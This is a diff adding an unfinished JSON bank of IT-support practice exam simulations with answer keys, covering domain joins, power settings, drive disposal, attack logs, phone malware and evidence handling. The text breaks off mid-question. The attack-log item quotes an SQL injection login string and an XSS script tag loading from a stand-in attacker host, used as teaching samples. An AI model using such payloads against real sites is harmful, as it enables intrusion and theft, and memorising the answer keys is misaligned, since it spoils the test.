@@ -1,0 +1,1632 @@
+{
+  "title": "PBQ exam 3",
+  "status": "needs-review",
+  "minutes": 45,
+  "passingScore": 700,
+  "questions": [
+    {
+      "id": "join-the-network",
+      "type": "simulation",
+      "objective": "1.7",
+      "prompt": "A new designer starts today with a new Windows laptop. Check the network, then choose the settings for the office and for travel.",
+      "explanation": "Read the real names with `net view` instead of guessing. Away from the office, use the Public profile and a VPN.",
+      "screens": [
+        {
+          "id": "notes",
+          "name": "Notes",
+          "text": "The office uses the domain corp.oak.example. Files are on the server FS01. The designer needs the Design folder as drive G:, also after a restart."
+        },
+        {
+          "id": "laptop",
+          "name": "Laptop",
+          "terminal": {
+            "prompt": "C:\\>",
+            "commands": [
+              {
+                "run": [
+                  "ipconfig",
+                  "ipconfig /all"
+                ],
+                "output": "   IPv4 Address. . . . . . . : 10.4.0.61\n   Subnet Mask . . . . . . . : 255.255.255.0\n   Default Gateway . . . . . : 10.4.0.1"
+              },
+              {
+                "run": [
+                  "ping fs01",
+                  "ping FS01"
+                ],
+                "output": "Reply from 10.4.0.20: bytes=32 time<1ms TTL=128"
+              },
+              {
+                "run": [
+                  "net view \\\\fs01"
+                ],
+                "output": "Shared resources at \\\\fs01\n\nShare name   Type   Comment\nArt          Disk   Old projects, read only\nDesignTeam   Disk   Design folder\nScans        Disk"
+              },
+              {
+                "run": [
+                  "net use"
+                ],
+                "output": "There are no entries in the list."
+              }
+            ]
+          }
+        },
+        {
+          "id": "office",
+          "name": "Office",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "One account should work on every office PC. What does the laptop join?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Domain"
+                },
+                {
+                  "id": "b",
+                  "text": "Homegroup"
+                },
+                {
+                  "id": "c",
+                  "text": "Workgroup"
+                }
+              ],
+              "answer": "a",
+              "why": "In a domain, accounts are kept in one place. In a workgroup, each PC has its own."
+            },
+            {
+              "id": "f2",
+              "label": "Which edition of Windows 11 can't do that?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Enterprise"
+                },
+                {
+                  "id": "b",
+                  "text": "Home"
+                },
+                {
+                  "id": "c",
+                  "text": "Pro"
+                }
+              ],
+              "answer": "b",
+              "why": "Home can't join a domain."
+            },
+            {
+              "id": "f3",
+              "label": "Path to the Design folder",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "\\\\DesignTeam\\FS01"
+                },
+                {
+                  "id": "b",
+                  "text": "\\\\FS01\\Design"
+                },
+                {
+                  "id": "c",
+                  "text": "\\\\FS01\\DesignTeam"
+                },
+                {
+                  "id": "d",
+                  "text": "C:\\FS01\\DesignTeam"
+                }
+              ],
+              "answer": "c",
+              "why": "A network path is two backslashes, the server, then the share. `net view` shows that the share is called DesignTeam."
+            },
+            {
+              "id": "f4",
+              "label": "Command that makes it drive G: and keeps it after a restart",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "ipconfig G: /renew"
+                },
+                {
+                  "id": "b",
+                  "text": "net use G: /delete"
+                },
+                {
+                  "id": "c",
+                  "text": "net use G: \\\\FS01\\DesignTeam /persistent:yes"
+                },
+                {
+                  "id": "d",
+                  "text": "net user G: \\\\FS01\\DesignTeam"
+                }
+              ],
+              "answer": "c",
+              "why": "`net use` connects drives. `net user` is for accounts, and `/persistent:yes` brings the drive back each time."
+            }
+          ]
+        },
+        {
+          "id": "travel",
+          "name": "Travel",
+          "fields": [
+            {
+              "id": "f5",
+              "label": "Network profile for hotel Wi-Fi",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Domain"
+                },
+                {
+                  "id": "b",
+                  "text": "Private"
+                },
+                {
+                  "id": "c",
+                  "text": "Public"
+                }
+              ],
+              "answer": "c",
+              "why": "Public hides the laptop from other devices on the network."
+            },
+            {
+              "id": "f6",
+              "label": "Open the Design folder safely from the hotel",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Connect to the office VPN first"
+                },
+                {
+                  "id": "b",
+                  "text": "Forward port 445 to FS01"
+                },
+                {
+                  "id": "c",
+                  "text": "Make the share public"
+                },
+                {
+                  "id": "d",
+                  "text": "Turn off the firewall"
+                }
+              ],
+              "answer": "a",
+              "why": "A VPN makes an encrypted path into the office. File sharing should never be open to the internet."
+            },
+            {
+              "id": "f7",
+              "label": "Phone hotspot with only 5 GB of data",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Set a static IP address"
+                },
+                {
+                  "id": "b",
+                  "text": "Turn on file sharing"
+                },
+                {
+                  "id": "c",
+                  "text": "Turn on metered connection"
+                },
+                {
+                  "id": "d",
+                  "text": "Use a proxy script"
+                }
+              ],
+              "answer": "c",
+              "why": "Windows then holds back large downloads, such as most updates."
+            }
+          ]
+        },
+        {
+          "id": "firewall",
+          "name": "Firewall",
+          "fields": [
+            {
+              "id": "f8",
+              "label": "The render app gets no answers from its license server, because the firewall blocks it",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Allow every port"
+                },
+                {
+                  "id": "b",
+                  "text": "Allow this app through the firewall"
+                },
+                {
+                  "id": "c",
+                  "text": "Turn the firewall off"
+                },
+                {
+                  "id": "d",
+                  "text": "Uninstall the antivirus"
+                }
+              ],
+              "answer": "b",
+              "why": "Open only what the app needs. The rest stays protected."
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "laptop-settings",
+      "type": "simulation",
+      "objective": "1.6",
+      "prompt": "A trainer's Windows laptop needs a few changes before a course. Turn each request into the right setting or Control Panel page.",
+      "explanation": "Power Options decides what lids, buttons and USB ports do. File Explorer Options decides which files and names you see.",
+      "screens": [
+        {
+          "id": "requests",
+          "name": "Requests",
+          "table": {
+            "columns": [
+              "Number",
+              "Request"
+            ],
+            "rows": [
+              [
+                "1",
+                "\"I close the lid when it's connected to the projector, and the picture has to stay on.\""
+              ],
+              [
+                "2",
+                "\"On battery, I leave it overnight in my bag. Keep my open files, but use no power.\""
+              ],
+              [
+                "3",
+                "\"My USB microphone drops out after a few quiet minutes.\""
+              ],
+              [
+                "4",
+                "\"I need to see if a file is really a .pdf or an .exe.\""
+              ],
+              [
+                "5",
+                "\"I can't find the AppData folder in my user folder.\""
+              ],
+              [
+                "6",
+                "\"Remove the old trial of a drawing app.\""
+              ],
+              [
+                "7",
+                "\"The microphone works, but Windows records from the wrong one.\""
+              ],
+              [
+                "8",
+                "\"I moved from Chicago to Denver and all my meetings are an hour off.\""
+              ]
+            ]
+          }
+        },
+        {
+          "id": "power",
+          "name": "Power Options",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "1. Closing the lid while plugged in",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Do nothing"
+                },
+                {
+                  "id": "b",
+                  "text": "Hibernate"
+                },
+                {
+                  "id": "c",
+                  "text": "Shut down"
+                },
+                {
+                  "id": "d",
+                  "text": "Sleep"
+                }
+              ],
+              "answer": "a",
+              "why": "With \"Do nothing\", the laptop keeps running with the lid closed."
+            },
+            {
+              "id": "f2",
+              "label": "2. Closing the lid on battery",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Do nothing"
+                },
+                {
+                  "id": "b",
+                  "text": "Hibernate"
+                },
+                {
+                  "id": "c",
+                  "text": "Shut down"
+                },
+                {
+                  "id": "d",
+                  "text": "Sleep"
+                }
+              ],
+              "answer": "b",
+              "why": "Hibernate saves open files to the drive and turns the power off. Sleep keeps using a little battery."
+            },
+            {
+              "id": "f3",
+              "label": "3. USB selective suspend",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Disabled"
+                },
+                {
+                  "id": "b",
+                  "text": "Enabled"
+                }
+              ],
+              "answer": "a",
+              "why": "This setting turns off USB devices that seem idle, which cuts out the microphone."
+            }
+          ]
+        },
+        {
+          "id": "explorer",
+          "name": "File Explorer Options",
+          "fields": [
+            {
+              "id": "f4",
+              "label": "4. Which setting?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Clear \"Hide extensions for known file types\""
+                },
+                {
+                  "id": "b",
+                  "text": "Clear \"Show file size information\""
+                },
+                {
+                  "id": "c",
+                  "text": "Turn on \"Launch folder windows in a separate process\""
+                },
+                {
+                  "id": "d",
+                  "text": "Turn on \"Use check boxes to select items\""
+                }
+              ],
+              "answer": "a",
+              "why": "Then the full name shows, such as report.pdf.exe, which is a program and not a document."
+            },
+            {
+              "id": "f5",
+              "label": "5. Which setting?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Always show menus"
+                },
+                {
+                  "id": "b",
+                  "text": "Expand to open folder"
+                },
+                {
+                  "id": "c",
+                  "text": "Show encrypted files in color"
+                },
+                {
+                  "id": "d",
+                  "text": "Show hidden files and folders"
+                }
+              ],
+              "answer": "d",
+              "why": "AppData is a hidden folder."
+            }
+          ]
+        },
+        {
+          "id": "pages",
+          "name": "Which page?",
+          "fields": [
+            {
+              "id": "f6",
+              "label": "6. The old trial app",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Date and Time"
+                },
+                {
+                  "id": "b",
+                  "text": "Device Manager"
+                },
+                {
+                  "id": "c",
+                  "text": "Indexing Options"
+                },
+                {
+                  "id": "d",
+                  "text": "Internet Options"
+                },
+                {
+                  "id": "e",
+                  "text": "Programs and Features"
+                },
+                {
+                  "id": "f",
+                  "text": "Sound"
+                },
+                {
+                  "id": "g",
+                  "text": "User Accounts"
+                }
+              ],
+              "answer": "e",
+              "why": "This is where you uninstall desktop programs."
+            },
+            {
+              "id": "f7",
+              "label": "7. The wrong microphone",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Date and Time"
+                },
+                {
+                  "id": "b",
+                  "text": "Device Manager"
+                },
+                {
+                  "id": "c",
+                  "text": "Indexing Options"
+                },
+                {
+                  "id": "d",
+                  "text": "Internet Options"
+                },
+                {
+                  "id": "e",
+                  "text": "Programs and Features"
+                },
+                {
+                  "id": "f",
+                  "text": "Sound"
+                },
+                {
+                  "id": "g",
+                  "text": "User Accounts"
+                }
+              ],
+              "answer": "f",
+              "why": "Pick the right one on the Recording tab and make it the default."
+            },
+            {
+              "id": "f8",
+              "label": "8. The meetings",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Date and Time"
+                },
+                {
+                  "id": "b",
+                  "text": "Device Manager"
+                },
+                {
+                  "id": "c",
+                  "text": "Indexing Options"
+                },
+                {
+                  "id": "d",
+                  "text": "Internet Options"
+                },
+                {
+                  "id": "e",
+                  "text": "Programs and Features"
+                },
+                {
+                  "id": "f",
+                  "text": "Sound"
+                },
+                {
+                  "id": "g",
+                  "text": "User Accounts"
+                }
+              ],
+              "answer": "a",
+              "why": "Change the time zone, not the clock itself."
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "old-drives",
+      "type": "simulation",
+      "objective": "2.9",
+      "prompt": "A clinic is clearing out its storage room. Choose what to do with each item, so that nobody can read the old data.",
+      "explanation": "Ask three things: may it be destroyed, does it still work, and will someone use it again? The answers decide between keeping, erasing and shredding.",
+      "screens": [
+        {
+          "id": "items",
+          "name": "Items",
+          "table": {
+            "columns": [
+              "Item",
+              "Condition",
+              "What happens next"
+            ],
+            "rows": [
+              [
+                "A: hard drive, patient records",
+                "Works",
+                "Leaves the building. The rules say it must be destroyed"
+              ],
+              [
+                "B: hard drive, office files",
+                "Works",
+                "Goes to another team inside the clinic"
+              ],
+              [
+                "C: SSD, office files",
+                "Works",
+                "Will be sold"
+              ],
+              [
+                "D: hard drive, payroll",
+                "Won't spin up",
+                "Trash"
+              ],
+              [
+                "E: hard drive, emails",
+                "Works",
+                "A lawyer asked to keep it for a court case"
+              ],
+              [
+                "F: laptop battery",
+                "Swollen",
+                "Trash"
+              ]
+            ]
+          }
+        },
+        {
+          "id": "choose",
+          "name": "What to do",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "A",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Delete the files"
+                },
+                {
+                  "id": "b",
+                  "text": "Format it quickly"
+                },
+                {
+                  "id": "c",
+                  "text": "Put it in the paper bin"
+                },
+                {
+                  "id": "d",
+                  "text": "Shred it"
+                }
+              ],
+              "answer": "d",
+              "why": "Destroying the drive is the only choice that meets the rule."
+            },
+            {
+              "id": "f2",
+              "label": "B",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Delete the files and empty the Recycle Bin"
+                },
+                {
+                  "id": "b",
+                  "text": "Drill holes in it"
+                },
+                {
+                  "id": "c",
+                  "text": "Format it quickly"
+                },
+                {
+                  "id": "d",
+                  "text": "Overwrite the whole drive, then use it again"
+                }
+              ],
+              "answer": "d",
+              "why": "Overwriting replaces the old data. The drive still works, so the other team can use it."
+            },
+            {
+              "id": "f3",
+              "label": "C",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Format it quickly"
+                },
+                {
+                  "id": "b",
+                  "text": "Hold a strong magnet to it"
+                },
+                {
+                  "id": "c",
+                  "text": "Shred it"
+                },
+                {
+                  "id": "d",
+                  "text": "Use the maker's secure erase"
+                }
+              ],
+              "answer": "d",
+              "why": "Secure erase clears every part of an SSD. A magnet does nothing to one, because it doesn't store data with magnetism."
+            },
+            {
+              "id": "f4",
+              "label": "D",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Drill or shred it"
+                },
+                {
+                  "id": "b",
+                  "text": "Format it quickly"
+                },
+                {
+                  "id": "c",
+                  "text": "Overwrite it with software"
+                },
+                {
+                  "id": "d",
+                  "text": "Throw it away, since it's broken"
+                }
+              ],
+              "answer": "a",
+              "why": "Software can't reach a drive that won't run, but a lab could still read the disks inside."
+            },
+            {
+              "id": "f5",
+              "label": "E",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Keep it unchanged in a locked place"
+                },
+                {
+                  "id": "b",
+                  "text": "Overwrite it"
+                },
+                {
+                  "id": "c",
+                  "text": "Sell it after a quick format"
+                },
+                {
+                  "id": "d",
+                  "text": "Shred it"
+                }
+              ],
+              "answer": "a",
+              "why": "Data that's needed for a court case may not be destroyed."
+            },
+            {
+              "id": "f6",
+              "label": "F",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Charge it once more"
+                },
+                {
+                  "id": "b",
+                  "text": "Press it flat"
+                },
+                {
+                  "id": "c",
+                  "text": "Put it in the trash"
+                },
+                {
+                  "id": "d",
+                  "text": "Take it to a battery recycling point"
+                }
+              ],
+              "answer": "d",
+              "why": "A swollen battery can catch fire. Keep it away from heat and don't press on it."
+            }
+          ]
+        },
+        {
+          "id": "proof",
+          "name": "Questions",
+          "fields": [
+            {
+              "id": "f7",
+              "label": "Another company shreds the drives. What do you ask for?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "A certificate of destruction"
+                },
+                {
+                  "id": "b",
+                  "text": "A discount card"
+                },
+                {
+                  "id": "c",
+                  "text": "A new warranty"
+                },
+                {
+                  "id": "d",
+                  "text": "The shredded parts by mail"
+                }
+              ],
+              "answer": "a",
+              "why": "It lists what was destroyed and when, which you need if someone checks."
+            },
+            {
+              "id": "f8",
+              "label": "Why isn't a quick format enough?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "It breaks the drive"
+                },
+                {
+                  "id": "b",
+                  "text": "It clears the list of files but leaves the data"
+                },
+                {
+                  "id": "c",
+                  "text": "It only works on SSDs"
+                },
+                {
+                  "id": "d",
+                  "text": "It takes too long"
+                }
+              ],
+              "answer": "b",
+              "why": "Recovery software can bring the files back."
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "attack-logs",
+      "type": "simulation",
+      "objective": "2.5",
+      "prompt": "You're looking at log entries from one bad week. Name each attack, then choose the best defense.",
+      "explanation": "Look at what the attacker sends and who gets hurt: code to the database, code to visitors, many guesses, many senders, or a device that pretends to be another.",
+      "screens": [
+        {
+          "id": "l1",
+          "name": "Web shop: login",
+          "output": "POST /login   user=' OR '1'='1' --   password=x\n200 OK        signed in as: admin",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "What attack is this? (login)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "f",
+              "why": "The attacker typed database code into the name box, and the database ran it."
+            }
+          ]
+        },
+        {
+          "id": "l2",
+          "name": "Web shop: reviews",
+          "output": "New review for \"Desk lamp\":\n  Great lamp! <script src=\"http://bad.example/steal.js\"></script>\nEveryone who opens the page now runs that script.",
+          "fields": [
+            {
+              "id": "f2",
+              "label": "What attack is this? (reviews)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "b",
+              "why": "The attacker's code runs in the browsers of other visitors."
+            }
+          ]
+        },
+        {
+          "id": "l3",
+          "name": "VPN",
+          "output": "02:14:01  sign-in failed  user=kpark  password try 1\n02:14:01  sign-in failed  user=kpark  password try 2\n02:14:02  sign-in failed  user=kpark  password try 3\n   ... 9,412 more in 40 minutes, same user",
+          "fields": [
+            {
+              "id": "f3",
+              "label": "What attack is this? (VPN)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "a",
+              "why": "It tries one password after another on one account."
+            }
+          ]
+        },
+        {
+          "id": "l4",
+          "name": "Web server",
+          "table": {
+            "columns": [
+              "Minute",
+              "Requests",
+              "Different senders"
+            ],
+            "rows": [
+              [
+                "14:00",
+                "310",
+                "85"
+              ],
+              [
+                "14:01",
+                "290,400",
+                "21,730"
+              ],
+              [
+                "14:02",
+                "305,900",
+                "22,118"
+              ]
+            ]
+          },
+          "fields": [
+            {
+              "id": "f4",
+              "label": "What attack is this? (web server)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "c",
+              "why": "Thousands of computers flood the server at once, so real visitors can't get in."
+            }
+          ]
+        },
+        {
+          "id": "l5",
+          "name": "Office network",
+          "terminal": {
+            "prompt": "C:\\>",
+            "commands": [
+              {
+                "run": [
+                  "arp -a"
+                ],
+                "output": "  Internet Address   Physical Address     Type\n  10.0.0.1  (router) 00-1c-42-9a-77-e0    dynamic\n  10.0.0.23          00-1c-42-9a-77-e0    dynamic\n  10.0.0.40          3c-52-82-11-0b-c4    dynamic"
+              }
+            ]
+          },
+          "fields": [
+            {
+              "id": "f5",
+              "label": "What attack is this? (office network)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "e",
+              "why": "The router and PC .23 show the same physical address. PC .23 pretends to be the router, so traffic passes through it."
+            }
+          ]
+        },
+        {
+          "id": "l6",
+          "name": "Wi-Fi scan",
+          "table": {
+            "columns": [
+              "Network",
+              "Security",
+              "Access point",
+              "Signal"
+            ],
+            "rows": [
+              [
+                "OakStaff",
+                "WPA3",
+                "Ceiling, hallway",
+                "-61 dBm"
+              ],
+              [
+                "OakStaff",
+                "Open",
+                "Unknown, near the parking lot",
+                "-38 dBm"
+              ]
+            ]
+          },
+          "fields": [
+            {
+              "id": "f6",
+              "label": "What attack is this? (Wi-Fi)",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Brute force"
+                },
+                {
+                  "id": "b",
+                  "text": "Cross-site scripting (XSS)"
+                },
+                {
+                  "id": "c",
+                  "text": "Distributed denial of service (DDoS)"
+                },
+                {
+                  "id": "d",
+                  "text": "Evil twin"
+                },
+                {
+                  "id": "e",
+                  "text": "On-path attack"
+                },
+                {
+                  "id": "f",
+                  "text": "SQL injection"
+                }
+              ],
+              "answer": "d",
+              "why": "Someone set up a stronger access point with the same name to catch people's data."
+            }
+          ]
+        }
+      ],
+      "fields": [
+        {
+          "id": "f7",
+          "label": "Best defense for the login page",
+          "options": [
+            {
+              "id": "a",
+              "text": "Buy a faster server"
+            },
+            {
+              "id": "b",
+              "text": "Check what users type and keep it apart from database commands"
+            },
+            {
+              "id": "c",
+              "text": "Hide the admin name"
+            },
+            {
+              "id": "d",
+              "text": "Use a longer page address"
+            }
+          ],
+          "answer": "b",
+          "why": "This is called input validation with parameterized queries. The database then treats the text only as text."
+        },
+        {
+          "id": "f8",
+          "label": "Best defense for the VPN",
+          "options": [
+            {
+              "id": "a",
+              "text": "Allow shorter passwords"
+            },
+            {
+              "id": "b",
+              "text": "Change the logo"
+            },
+            {
+              "id": "c",
+              "text": "Lock the account after a few tries, and use MFA"
+            },
+            {
+              "id": "d",
+              "text": "Turn off the log"
+            }
+          ],
+          "answer": "c",
+          "why": "A lockout stops the guessing. With multifactor authentication (MFA), a guessed password isn't enough."
+        }
+      ]
+    },
+    {
+      "id": "phone-trouble",
+      "type": "simulation",
+      "objective": "3.3",
+      "prompt": "Three employees bring in phones that act up. Look at each phone and choose what's wrong and what to do.",
+      "explanation": "Look at where an app came from, what it may use and how much data it sends. A web page that says \"virus\" is only a web page.",
+      "screens": [
+        {
+          "id": "p1",
+          "name": "Phone 1: Android",
+          "text": "The battery is empty by noon, and the data plan is used up.",
+          "table": {
+            "columns": [
+              "App",
+              "Installed from",
+              "Data in background",
+              "Can use"
+            ],
+            "rows": [
+              [
+                "Mail",
+                "Play Store",
+                "0.2 GB",
+                "Contacts"
+              ],
+              [
+                "SuperTorch flashlight",
+                "A website (APK file)",
+                "9.6 GB",
+                "Contacts, messages, microphone"
+              ],
+              [
+                "Maps",
+                "Play Store",
+                "0.4 GB",
+                "Location"
+              ]
+            ]
+          },
+          "fields": [
+            {
+              "id": "f1",
+              "label": "Which app is the problem?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Mail"
+                },
+                {
+                  "id": "b",
+                  "text": "Maps"
+                },
+                {
+                  "id": "c",
+                  "text": "SuperTorch flashlight"
+                }
+              ],
+              "answer": "c",
+              "why": "A flashlight has no reason to read messages or send 9.6 GB."
+            },
+            {
+              "id": "f2",
+              "label": "What do you do first with the app?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Give it more permissions"
+                },
+                {
+                  "id": "b",
+                  "text": "Turn on dark mode"
+                },
+                {
+                  "id": "c",
+                  "text": "Uninstall it"
+                },
+                {
+                  "id": "d",
+                  "text": "Update it from the same website"
+                }
+              ],
+              "answer": "c",
+              "why": "Remove it, then scan the phone."
+            },
+            {
+              "id": "f3",
+              "label": "How do you stop this from happening again?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Block installs from unknown sources"
+                },
+                {
+                  "id": "b",
+                  "text": "Buy more data"
+                },
+                {
+                  "id": "c",
+                  "text": "Turn off Play Protect"
+                },
+                {
+                  "id": "d",
+                  "text": "Turn on developer mode"
+                }
+              ],
+              "answer": "a",
+              "why": "Apps from the official store are checked. This one came from a website."
+            }
+          ]
+        },
+        {
+          "id": "p2",
+          "name": "Phone 2: iPhone",
+          "output": "Management system:\n  Device:       iPhone, sales\n  Status:       NOT ALLOWED\n  Reason:       Jailbreak found\n  Company mail: blocked\nUser: \"A friend did that so I could get free apps.\"",
+          "fields": [
+            {
+              "id": "f4",
+              "label": "Why is this phone blocked?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "It has too many photos"
+                },
+                {
+                  "id": "b",
+                  "text": "Its battery is worn out"
+                },
+                {
+                  "id": "c",
+                  "text": "Its built-in protection was removed"
+                },
+                {
+                  "id": "d",
+                  "text": "Its screen is cracked"
+                }
+              ],
+              "answer": "c",
+              "why": "Jailbreaking removes Apple's limits, so any app can get in. On Android, this is called rooting."
+            },
+            {
+              "id": "f5",
+              "label": "How does it get company mail back?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Hide the jailbreak"
+                },
+                {
+                  "id": "b",
+                  "text": "Restore iOS, then enroll it again"
+                },
+                {
+                  "id": "c",
+                  "text": "Set up mail by hand"
+                },
+                {
+                  "id": "d",
+                  "text": "Turn off the management system"
+                }
+              ],
+              "answer": "b",
+              "why": "A restore puts a clean iOS back on. Then the management system can trust the phone."
+            }
+          ]
+        },
+        {
+          "id": "p3",
+          "name": "Phone 3: Android",
+          "output": "Pop-up in the browser:\n  \"(3) VIRUSES FOUND! Tap CLEAN NOW to save your phone\"\nPlay Protect: no harmful apps found\nApps installed this month: none",
+          "fields": [
+            {
+              "id": "f6",
+              "label": "What is it?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "A fake warning from a website"
+                },
+                {
+                  "id": "b",
+                  "text": "A message from Google"
+                },
+                {
+                  "id": "c",
+                  "text": "A real virus scan"
+                },
+                {
+                  "id": "d",
+                  "text": "A system update"
+                }
+              ],
+              "answer": "a",
+              "why": "Web pages can't scan a phone. The real scanner found nothing."
+            },
+            {
+              "id": "f7",
+              "label": "What should the user do?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Call the phone company"
+                },
+                {
+                  "id": "b",
+                  "text": "Close the tab and clear the browser's data"
+                },
+                {
+                  "id": "c",
+                  "text": "Tap CLEAN NOW"
+                },
+                {
+                  "id": "d",
+                  "text": "Type in the phone's PIN"
+                }
+              ],
+              "answer": "b",
+              "why": "Tapping the button could install the real problem."
+            },
+            {
+              "id": "f8",
+              "label": "The same pop-up returns, because a site may send notifications. What do you do?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Buy a new phone"
+                },
+                {
+                  "id": "b",
+                  "text": "Remove that site's notification permission"
+                },
+                {
+                  "id": "c",
+                  "text": "Turn off Wi-Fi for good"
+                },
+                {
+                  "id": "d",
+                  "text": "Turn the volume down"
+                }
+              ],
+              "answer": "b",
+              "why": "The user once tapped \"Allow\". You can take that back in the browser's site settings."
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "evidence",
+      "type": "simulation",
+      "objective": "4.6",
+      "prompt": "An employee reports that a coworker's office PC holds stolen customer data. You're the first technician there. Handle the PC so that the evidence can be used later.",
+      "explanation": "Report, protect, write down. The aim is to prove that nothing changed between the desk and the courtroom.",
+      "screens": [
+        {
+          "id": "scene",
+          "name": "At the desk",
+          "output": "The PC is on and signed in.\nOpen windows: a file copy to a USB stick, a chat app.\nThe coworker isn't there.\nCompany policy: \"Report to the security manager.\nDon't look through the files yourself.\"",
+          "fields": [
+            {
+              "id": "f1",
+              "label": "What do you do first?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Ask the coworker in the chat"
+                },
+                {
+                  "id": "b",
+                  "text": "Delete the stolen data"
+                },
+                {
+                  "id": "c",
+                  "text": "Finish the file copy"
+                },
+                {
+                  "id": "d",
+                  "text": "Report it to the security manager"
+                }
+              ],
+              "answer": "d",
+              "why": "The policy names who decides. That person calls in lawyers or the police if needed."
+            },
+            {
+              "id": "f2",
+              "label": "What do you do with the PC until they come?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Install a cleanup tool"
+                },
+                {
+                  "id": "b",
+                  "text": "Keep everyone away from it and write down what you see"
+                },
+                {
+                  "id": "c",
+                  "text": "Restart it"
+                },
+                {
+                  "id": "d",
+                  "text": "Use it to search for more files"
+                }
+              ],
+              "answer": "b",
+              "why": "Every click changes something. Notes with times help later."
+            }
+          ]
+        },
+        {
+          "id": "collect",
+          "name": "Collecting evidence",
+          "text": "The security team collects data in order, starting with what disappears first.",
+          "fields": [
+            {
+              "id": "f3",
+              "label": "Collect first",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Backups in another building"
+                },
+                {
+                  "id": "b",
+                  "text": "Files on the drive"
+                },
+                {
+                  "id": "c",
+                  "text": "Memory (RAM)"
+                }
+              ],
+              "answer": "c",
+              "why": "It's gone as soon as the power is off."
+            },
+            {
+              "id": "f4",
+              "label": "Collect second",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Backups in another building"
+                },
+                {
+                  "id": "b",
+                  "text": "Files on the drive"
+                },
+                {
+                  "id": "c",
+                  "text": "Memory (RAM)"
+                }
+              ],
+              "answer": "b",
+              "why": "They stay without power, but they can still be changed."
+            },
+            {
+              "id": "f5",
+              "label": "Collect last",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Backups in another building"
+                },
+                {
+                  "id": "b",
+                  "text": "Files on the drive"
+                },
+                {
+                  "id": "c",
+                  "text": "Memory (RAM)"
+                }
+              ],
+              "answer": "a",
+              "why": "They change the least. This is called the order of volatility."
+            },
+            {
+              "id": "f6",
+              "label": "How do they look through the drive without changing it?",
+              "options": [
+                {
+                  "id": "a",
+                  "text": "Defragment it first"
+                },
